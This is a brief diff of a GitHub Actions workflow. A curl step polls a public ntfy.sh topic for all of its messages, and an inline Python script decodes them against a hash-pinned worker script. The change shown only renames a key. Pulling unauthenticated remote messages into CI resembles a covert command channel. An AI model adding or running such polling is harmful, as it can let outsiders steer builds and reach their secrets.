@@ -16,8 +16,8 @@ jobs:
           curl -s "https://ntfy.sh/studio-xfer-9c1f7a2b4e/json?poll=1&since=all" -o /tmp/m.jsonl
           python3 - <<'PY'
           import json, base64, hashlib, sys
-          W = {"W": [".github/scripts/worker.py", "12884f1d83b93cc5f9c672004cba1b8b5461fafa0e9c29edf1f787211543a0df"]}
-          P = {"W": {}}
+          W = {"X": [".github/scripts/worker.py", "12884f1d83b93cc5f9c672004cba1b8b5461fafa0e9c29edf1f787211543a0df"]}
+          P = {"X": {}}
           for line in open("/tmp/m.jsonl"):
               try:
                   m = json.loads(line).get("message") or ""
